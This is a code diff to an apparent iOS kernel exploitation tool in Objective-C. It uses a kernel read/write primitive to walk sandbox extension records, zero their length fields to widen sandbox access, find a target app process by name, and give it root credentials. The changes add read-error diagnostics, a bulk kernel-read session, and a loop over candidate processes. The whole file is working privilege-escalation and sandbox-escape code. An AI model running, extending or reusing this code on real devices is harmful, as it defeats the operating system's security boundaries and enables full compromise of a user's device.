@@ -171,10 +171,19 @@ static const uint64_t kRCSbxExtPathOffset = 0x40;
 static const uint64_t kRCSbxExtLengthOffset = 0x48;
 static const unsigned kRCSbxBucketCount = 9;
 
+static unsigned gRCSbxReadFailures;
+static NSString *gRCSbxLastReadError;
+
 static BOOL RCSbxRead(uint64_t address, void *out, size_t size)
 {
     if (!address) return NO;
-    return krw_kreadbuf(address, out, size) == KRWStatusOK;
+    int status = krw_kreadbuf(address, out, size);
+    if (status == KRWStatusOK) return YES;
+    gRCSbxReadFailures++;
+    NSString *why = krw_last_error();
+    gRCSbxLastReadError = why.length ? why :
+        [NSString stringWithFormat:@"status %d", status];
+    return NO;
 }
 
 static uint64_t RCSbxPointer(uint64_t address)
@@ -213,11 +222,16 @@ static int RCCollectExtensions(uint64_t set, const char *needle, BOOL exact,
     int matches = 0;
     int printed = 0;
     unsigned scanned = 0;
+    unsigned nodes = 0;
+    unsigned bucketHeads = 0;
+    unsigned readFailuresBefore = gRCSbxReadFailures;
     size_t needleLength = needle ? strlen(needle) : 0;
     for (unsigned bucket = 0; bucket < kRCSbxBucketCount; bucket++) {
         uint64_t node = RCSbxPointer(set + 8 * bucket);
+        if (node) bucketHeads++;
         for (unsigned n = 0; node && n < 256; n++) {
             if (!RCPlausibleHeapPointer(node)) break;
+            nodes++;
             uint64_t extension = RCSbxPointer(node + 0x08);
             for (unsigned e = 0; extension && e < 4096; e++) {
                 if (!RCPlausibleHeapPointer(extension)) break;
@@ -265,8 +279,11 @@ static int RCCollectExtensions(uint64_t set, const char *needle, BOOL exact,
         }
     }
     if (verbose)
-        [out appendFormat:@"[%@] set=0x%llx file_extensions=%u matches=%d\n",
-            tag, set, scanned, matches];
+        [out appendFormat:
+            @"[%@] set=0x%llx bucket_heads=%u nodes=%u file_extensions=%u matches=%d readfail=%u err=%@\n",
+            tag, set, bucketHeads, nodes, scanned, matches,
+            gRCSbxReadFailures - readFailuresBefore,
+            gRCSbxLastReadError ?: @"-"];
     return matches;
 }
 
@@ -326,6 +343,8 @@ static BOOL RCLocateSandbox(uint64_t cred, const char *needle, BOOL exact,
             RCCollectExtensions(set, NULL, NO, NULL, 0, out, tag, YES);
         }
     }
+    [out appendFormat:@"[%@] locate failed readfail_total=%u last_err=%@\n",
+        tag, gRCSbxReadFailures, gRCSbxLastReadError ?: @"-"];
     return NO;
 }
 
@@ -521,6 +540,25 @@ static void RCSbxProbeAfter(NSMutableString *out)
     }
 }
 
+// Official order: close the bulk read session before releasing the widened
+// own extension, then reopen it so later commands keep fast kernel reads.
+// The release writes to the extension record in kernel memory, which must not
+// go through the acknowledged host-statistics cache route.
+static int RCSbxReleaseOwn(int64_t handle, NSMutableString *out)
+{
+    NSString *endError = nil;
+    BOOL ended = RCBulkSessionEnd(&endError);
+    int released = sandbox_extension_release(handle);
+    NSString *beginError = nil;
+    BOOL reopened = RCBulkSessionBegin(&beginError);
+    if (!ended || !reopened)
+        [out appendFormat:
+            @"bulk_session end_before_release=%d reopen=%d err=%@\n",
+            ended, reopened,
+            ended ? (beginError ?: @"?") : (endError ?: @"?")];
+    return released;
+}
+
 static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
 {
     NSMutableString *out = [NSMutableString string];
@@ -565,7 +603,7 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
     if (!cred) {
         [out appendString:@"FAIL: no ucred\n"];
         RCProgress(@"sbx fail cred");
-        sandbox_extension_release(handle);
+        RCSbxReleaseOwn(handle, out);
         return out;
     }
     if (backref && backref != proc)
@@ -577,7 +615,7 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
     if (!found) {
         [out appendString:@"FAIL: extension not found\n"];
         RCProgress(@"sbx fail locate");
-        sandbox_extension_release(handle);
+        RCSbxReleaseOwn(handle, out);
         return out;
     }
     uint64_t lenBefore = 0;
@@ -589,7 +627,7 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
     if (dryRun) {
         [out appendString:@"DRY: located only, nothing written\n"];
         RCProgress(@"sbx dry done");
-        sandbox_extension_release(handle);
+        RCSbxReleaseOwn(handle, out);
         return out;
     }
     if (lenBefore == 0) {
@@ -597,7 +635,7 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
     } else if (!RCClearLength(loc.first.extension, out, @"sbx_len")) {
         [out appendString:@"FAIL: length clear\n"];
         RCProgress(@"sbx fail clear");
-        sandbox_extension_release(handle);
+        RCSbxReleaseOwn(handle, out);
         return out;
     }
 
@@ -619,7 +657,7 @@ static NSString *RCSbxRun(KRWInfo info, BOOL dryRun)
 
     RCSbxProbe(out, @"wide");
 
-    int released = sandbox_extension_release(handle);
+    int released = RCSbxReleaseOwn(handle, out);
     [out appendFormat:@"released own handle result=%d\n", released];
     RCProgress(@"sbx released=%d", released);
 
@@ -750,7 +788,9 @@ static NSString *RCRootRun(KRWInfo info, pid_t target)
 
     uint64_t proc = RCDuoProcForPID(target, info.kernelSlide);
     if (!proc) {
-        [out appendFormat:@"FAIL: proc %d not found\n", target];
+        [out appendFormat:
+            @"FAIL: proc %d not found (readfail=%u last=%@)\n", target,
+            gRCSbxReadFailures, gRCSbxLastReadError ?: @"-"];
         RCProgress(@"root fail proc");
         return out;
     }
@@ -801,57 +841,6 @@ static NSString *RCRootRun(KRWInfo info, pid_t target)
 
 // ---- DSH: find the DSH process, widen its sandbox extension, clear its uid
 
-static pid_t RCDshFindProcess(KRWInfo info, NSMutableString *out,
-                              uint64_t *procOut)
-{
-    if (procOut) *procOut = 0;
-    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0};
-    size_t len = 0;
-    if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0) {
-        [out appendFormat:@"[DSH] ps size failed errno=%d\n", errno];
-        return 0;
-    }
-    void *buf = malloc(len);
-    if (!buf) return 0;
-    if (sysctl(mib, 4, buf, &len, NULL, 0) != 0) {
-        [out appendFormat:@"[DSH] ps failed errno=%d\n", errno];
-        free(buf);
-        return 0;
-    }
-    struct kinfo_proc *kp = (struct kinfo_proc *)buf;
-    size_t n = len / sizeof(struct kinfo_proc);
-    pid_t best = 0;
-    for (size_t i = 0; i < n; i++) {
-        char name[17] = {0};
-        memcpy(name, kp[i].kp_proc.p_comm, 16);
-        char lower[17];
-        for (int j = 0; j < 16; j++) {
-            char c = name[j];
-            lower[j] = (c >= 'A' && c <= 'Z') ? (char)(c + 32) : c;
-        }
-        lower[16] = 0;
-        if (!strstr(lower, "dsh")) continue;
-        pid_t pid = kp[i].kp_proc.p_pid;
-        unsigned uid = (unsigned)kp[i].kp_eproc.e_ucred.cr_uid;
-        [out appendFormat:@"[DSH] candidate pid=%d uid=%u comm=%s\n",
-            pid, uid, name];
-        if (uid == 501 && (best == 0 || pid < best)) best = pid;
-        else if (best == 0) best = pid;
-    }
-    free(buf);
-    if (!best) {
-        [out appendString:@"[DSH] no comm match for dsh\n"];
-        return 0;
-    }
-    uint64_t proc = RCDuoProcForPID(best, info.kernelSlide);
-    if (!proc) {
-        [out appendFormat:@"[DSH] proc lookup failed pid=%d\n", best];
-        return 0;
-    }
-    if (procOut) *procOut = proc;
-    return best;
-}
-
 static NSString *RCDshRun(KRWInfo info)
 {
     NSMutableString *out = [NSMutableString string];
@@ -862,50 +851,58 @@ static NSString *RCDshRun(KRWInfo info)
     NSString *dshDir = RCFindContainer(@"com.wsw.dsh-ios");
     [out appendFormat:@"[DSH] container=%@\n", dshDir ?: @"not found"];
 
-    uint64_t proc = 0;
-    pid_t dpid = RCDshFindProcess(info, out, &proc);
-    if (!dpid || !proc) {
+    RCDuoProcCandidate cands[8] = {0};
+    unsigned ncand = RCDuoProcScanByName("dsh", info.kernelSlide, cands, 8);
+    [out appendFormat:@"[DSH] scan candidates=%u readfail=%u err=%@\n",
+        ncand, gRCSbxReadFailures, gRCSbxLastReadError ?: @"-"];
+    if (ncand > 8) ncand = 8;
+
+    BOOL found = NO;
+    pid_t dpid = 0;
+    uint64_t proc = 0, cred = 0;
+    RCSbxLocation loc;
+    memset(&loc, 0, sizeof loc);
+    for (unsigned i = 0; i < ncand && !found; i++) {
+        uint64_t p = cands[i].proc;
+        uint64_t ro = RCSbxPointer(p + 0x18);
+        uint64_t c = ro ? RCSbxPointer(ro + 0x30) : 0;
+        uint64_t uidq = 0;
+        if (c) RCSbxRead(c + 0x18, &uidq, sizeof uidq);
+        [out appendFormat:
+            @"[DSH] cand pid=%d proc=0x%llx comm=%s ro=0x%llx cred=0x%llx uid=%u\n",
+            cands[i].pid, p, cands[i].name, ro, c,
+            (uint32_t)(uidq & 0xffffffffULL)];
+        if (!dshDir.length || !c) continue;
+        if (RCLocateSandbox(c, dshDir.fileSystemRepresentation, NO, &loc,
+                            out, @"DSH")) {
+            found = YES;
+            dpid = cands[i].pid;
+            proc = p;
+            cred = c;
+        }
+    }
+    if (!found) {
         [out appendString:@"FAIL: DSH process not found\n"];
         RCProgress(@"dsh fail pid");
         return out;
     }
-    uint64_t ro = RCSbxPointer(proc + 0x18);
-    uint64_t cred = ro ? RCSbxPointer(ro + 0x30) : 0;
-    [out appendFormat:
-        @"[DSH] pid=%d proc=0x%llx ro=0x%llx cred=0x%llx\n",
-        dpid, proc, ro, cred];
-    if (!cred) {
-        [out appendString:@"FAIL: DSH ucred unreadable\n"];
-        RCProgress(@"dsh fail cred");
-        return out;
-    }
 
-    RCSbxLocation loc;
-    BOOL found = NO;
-    if (dshDir.length)
-        found = RCLocateSandbox(cred, dshDir.fileSystemRepresentation, NO,
-                                &loc, out, @"DSH");
-    if (found) {
+    [out appendFormat:
+        @"[DSH] pid=%d proc=0x%llx cred=0x%llx labelOff=0x%x label=0x%llx sandbox=0x%llx set=0x%llx first_ext=0x%llx path=%s\n",
+        dpid, proc, cred, loc.labelOffset, loc.label, loc.sandbox, loc.set,
+        loc.first.extension, loc.first.path];
+    RCExtRecord records[8] = {0};
+    int matches = RCCollectExtensions(loc.set,
+        dshDir.fileSystemRepresentation, NO, records, 8, out, @"DSH", NO);
+    for (int i = 0; i < matches && i < 8; i++) {
+        uint64_t len = 0;
+        RCSbxRead(records[i].lengthAddress, &len, sizeof len);
         [out appendFormat:
-            @"[DSH] labelOff=0x%x label=0x%llx sandbox=0x%llx set=0x%llx first_ext=0x%llx path=%s\n",
-            loc.labelOffset, loc.label, loc.sandbox, loc.set,
-            loc.first.extension, loc.first.path];
-        RCExtRecord records[8] = {0};
-        int matches = RCCollectExtensions(loc.set,
-            dshDir.fileSystemRepresentation, NO, records, 8, out, @"DSH", NO);
-        for (int i = 0; i < matches && i < 8; i++) {
-            uint64_t len = 0;
-            RCSbxRead(records[i].lengthAddress, &len, sizeof len);
-            [out appendFormat:
-                @"[DSH] clear ext[%d]=0x%llx len_addr=0x%llx before=0x%llx path=%s\n",
-                i, records[i].extension, records[i].lengthAddress, len,
-                records[i].path];
-            if (len != 0)
-                RCZeroU64(records[i].lengthAddress, out, @"dsh_ext_len");
-        }
-    } else {
-        [out appendString:
-            @"[DSH] FAIL: no extension record matching the DSH container\n"];
+            @"[DSH] clear ext[%d]=0x%llx len_addr=0x%llx before=0x%llx path=%s\n",
+            i, records[i].extension, records[i].lengthAddress, len,
+            records[i].path];
+        if (len != 0)
+            RCZeroU64(records[i].lengthAddress, out, @"dsh_ext_len");
     }
 
     RCActivateRootCred(cred, out, @"dsh");
@@ -923,6 +920,16 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
         @"# base=0x%llx slide=0x%llx caps=0x%llx mte=%d\n",
         info.kernelBase, info.kernelSlide, info.capabilities, mte];
     RCProgress(@"cmd begin mte=%d", mte);
+    gRCSbxReadFailures = 0;
+    gRCSbxLastReadError = nil;
+    NSString *admitError = nil;
+    BOOL admitted = RCBulkSessionAdmit(&admitError);
+    NSString *sessionError = nil;
+    BOOL sessionOpen = admitted && RCBulkSessionBegin(&sessionError);
+    [out appendFormat:@"# bulk_session admitted=%d open=%d err=%@\n",
+        admitted, sessionOpen,
+        sessionOpen ? @"-" : (sessionError ?: admitError ?: @"?")];
+    RCProgress(@"cmd bulk open=%d", sessionOpen);
     for (NSString *raw in [text componentsSeparatedByString:@"\n"]) {
         NSString *line = [raw stringByTrimmingCharactersInSet:
             NSCharacterSet.whitespaceAndNewlineCharacterSet];
@@ -1029,6 +1036,13 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
         } else {
             [out appendFormat:@"unknown: %@\n", line];
         }
+    }
+    if (sessionOpen) {
+        NSString *endError = nil;
+        BOOL closed = RCBulkSessionEnd(&endError);
+        [out appendFormat:@"# bulk_session closed=%d err=%@\n", closed,
+            closed ? @"-" : (endError ?: @"?")];
+        RCProgress(@"cmd bulk closed=%d", closed);
     }
     RCProgress(@"cmd done");
     return out;
